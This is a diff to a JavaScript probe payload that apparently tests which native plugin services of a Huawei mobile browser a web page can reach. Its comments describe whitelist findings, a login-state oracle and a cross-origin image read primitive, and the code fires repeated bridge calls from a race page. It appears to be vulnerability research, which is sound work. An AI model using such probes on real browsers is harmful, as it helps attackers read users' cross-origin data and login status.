@@ -37,12 +37,14 @@ var RACE_URL = new URL('./race.html', location.href).href;
 var LATE_ROUNDS = [9000, 12000, 15000, 18000]; /* 晚场保险轮询时刻(ms) */
 
 /* 与race.html的payload保持一致（改需同步）
- * v3.2探测面：通配符白名单服务（preset `*.*`对所有域名开放）
- *   linkedLogin.isLogin —— 登录态预言机（NO_LOGIN vs NOT_IN_WHITELIST错误码不同）
- *   linkedLogin.login   —— 云控clientId+域名白名单
- *   translation.*       —— 窗口级token门（getImageInfo=跨源图片读取原语）
- *   report.eventReport  —— 配置写的是browser.eventReport，插件服务名却是report（配置错位）
- *   app.getPluginList   —— sanity（上轮已实证真执行） */
+ * v3.2探测面（设备6.11.2.300实测云控白名单 browser-preference:common_js_sdk_config）：
+ *   *.* => translation.*;browserAds.*;report.eventReport;sniffer.*
+ *   xiaoyi.huawei.com => browser.*;search.*;mcpAccount.*;app.*;geoLocation.*
+ *   linkedLogin.* 仅限10个华为域名（xiaoyi不在内，预期URL白名单拒绝）
+ *   report.eventReport：云控已修正服务名（preset里错写browser.eventReport），
+ *     可达插件但被"未注入翻译JS"检查拦（ReportPlugin.ets:117）
+ *   browserAds.queryHideElement：自域广告隐藏规则（仅用户开启隐藏元素时注册）
+ *   sniffer.reportResourceInfo：全外部tab注册，仅上报无回传 */
 function WIN_PAYLOAD() {
   if (window.__H016_DONE) { return; }
   window.__H016_DONE = 1;
@@ -70,8 +72,10 @@ function WIN_PAYLOAD() {
     tried++;
     call('p_ll_islogin_' + tried, 'linkedLogin', 'isLogin',
       { clientId: 'H016probe' });
-    call('p_ll_login_' + tried, 'linkedLogin', 'login',
-      { clientId: 'H016probe', redirectUri: 'https://h016.invalid/cb', scope: 'profile', state: 'H016' });
+    call('p_ads_query_' + tried, 'browserAds', 'queryHideElement',
+      [{ host: 'xiaoyi.huawei.com' }]);
+    call('p_sniff_res_' + tried, 'sniffer', 'reportResourceInfo',
+      [JSON.stringify({ url: ['https://xiaoyi.huawei.com/x.mp4'] })]);
     call('p_tr_text_' + tried, 'translation', 'translateLanguage',
       [JSON.stringify({ token: 'H016probe', originContent: ['hello world'], dstLanguage: 'zh', id: 1 })]);
     call('p_tr_img_' + tried, 'translation', 'getImageInfo',
